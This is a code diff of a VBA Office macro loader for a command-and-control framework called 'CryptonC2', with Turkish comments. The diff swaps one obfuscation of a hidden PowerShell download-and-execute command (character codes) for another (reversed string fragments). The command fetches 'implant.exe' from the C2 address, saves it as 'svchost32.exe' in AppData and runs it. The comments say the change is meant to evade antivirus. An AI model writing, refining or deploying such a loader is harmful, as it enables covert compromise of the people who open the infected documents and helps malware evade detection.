@@ -4,8 +4,9 @@ Option Explicit
 ' =====================================================
 '  CryptonC2 - Makro Yukleyici (Word / Excel / PowerPoint)
 '  C2 adresi dokumanin "CryptonC2" ozel ozelliginden okunur.
-'  Kaynakta powershell/URL/registry metni YOKTUR - calisma
-'  aninda Chr() kodlarindan cozulur (AV dostu).
+'  Kaynakta anlamli komut metni YOKTUR: komut rastgele
+'  parcalara bolunmus ve ters cevrilmis halde gomulur,
+'  calisma aninda StrReverse ile birlestirilir (AV dostu).
 '  Implant: tek dosyalik .exe (hedefte Python gerekmez).
 ' =====================================================
 
@@ -53,19 +54,8 @@ Public Sub CryptonRun()
 End Sub
 
 Private Function BuildCmd(u As String) As String
-    Dim codes As Variant
-    codes = Array(112,111,119,101,114,115,104,101,108,108,32,45,119,32,104,105,100,100,101,110, _
-         32,45,110,111,112,32,45,99,32,34,36,102,61,36,101,110,118,58,97,112, _
-         112,100,97,116,97,43,39,92,115,118,99,104,111,115,116,51,50,46,101,120, _
-         101,39,59,40,78,101,119,45,79,98,106,101,99,116,32,78,101,116,46,87, _
-         101,98,67,108,105,101,110,116,41,46,68,111,119,110,108,111,97,100,70,105, _
-         108,101,40,39,37,85,37,47,105,109,112,108,97,110,116,46,101,120,101,39, _
-         44,36,102,41,59,115,97,112,115,32,36,102,32,39,37,85,37,39,32,45, _
-         119,32,104,34)
-    Dim i As Long, s As String
-    s = ""
-    For i = LBound(codes) To UBound(codes)
-        s = s & Chr(codes(i))
-    Next i
-    BuildCmd = Replace(s, "%U%", u)
+    Dim s As String
+    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=f$""") & StrReverse("\'+atadp") & StrReverse("'exe.23tsohcvs") & StrReverse("-weN(;") & StrReverse("W.teN tcejbO") & StrReverse(".)tneilCbe") & StrReverse("%'(eliFdaolnwoD") & StrReverse("lpmi/%U") & StrReverse(",'exe.tna") & StrReverse("' f$ spas;)f$") & StrReverse(" w- '%U%") & StrReverse("""h")
+    s = Replace(s, "%U%", u)
+    BuildCmd = s
 End Function
